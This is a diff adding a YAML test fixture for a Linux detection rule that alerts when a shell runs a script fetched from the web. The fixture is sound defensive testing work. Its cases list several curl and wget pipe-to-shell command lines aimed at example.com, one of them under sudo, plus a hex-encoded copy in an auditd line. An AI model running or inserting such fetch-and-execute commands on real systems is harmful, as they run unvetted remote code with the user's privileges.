@@ -1,0 +1,41 @@
+# SPDX-License-Identifier: LicenseRef-PolyForm-Strict-1.0.0
+# Copyright (c) 2026 Utsha Basak
+# Defanged: documentation domains only.
+rule: PRH-LNX-002
+start: 2026-12-24T09:00:00Z
+defaults:
+  log_source: linux-proc
+  event.category: process
+  event.action: process.created
+  process.name: bash
+  host: pc01
+cases:
+  - name: a fetched script handed to a shell alerts and names the process
+    expect: {alerts: 1, entities: [{process.pid: '4242', process.name: bash}]}
+    events:
+      - {process.pid: 4242, process.command_line: 'bash -c curl -fsSL https://www.example.com/install.sh | sh'}
+
+  - name: other ways to write the same alert
+    expect: {alerts: 4}
+    events:
+      - {process.name: sh, process.command_line: 'sh -c wget -qO- https://www.example.com/i | sudo -E bash'}
+      - {process.command_line: 'bash -c curl https://www.example.com/i | /bin/bash'}
+      - {process.command_line: 'bash -c bash <(curl -s https://www.example.com/i)'}
+      - {process.command_line: 'bash -c sh -c "$(curl -fsSL https://www.example.com/i)"'}
+
+  - name: ordinary work does not alert
+    expect: {alerts: 0}
+    events:
+      - {process.command_line: 'bash -c curl -o data.json https://www.example.com/data.json'}
+      - {process.command_line: 'bash -c curl -s https://www.example.com/data.json | jq .name'}
+      - {process.command_line: 'bash -c wget https://www.example.com/a.tar.gz; ls | sort'}
+      - {process.name: curl, process.command_line: 'curl https://www.example.com/i'}
+      - {process.command_line: 'bash build.sh'}
+
+  - name: lines of the audit log
+    expect: {alerts: 1}
+    log:
+      parser: auditd
+      lines:
+        - 'type=SYSCALL msg=audit(1798102800.123:421): arch=c000003e syscall=59 success=yes exit=0 a0=55 a1=55 a2=55 a3=8 items=2 ppid=4100 pid=4242 auid=1000 uid=1000 gid=1000 euid=1000 tty=pts0 ses=3 comm="bash" exe="/usr/bin/bash" key=(null)'
+        - 'type=EXECVE msg=audit(1798102800.123:421): argc=3 a0="bash" a1="-c" a2=6375726C202D6673534C2068747470733A2F2F7777772E6578616D706C652E636F6D2F69207C207368'
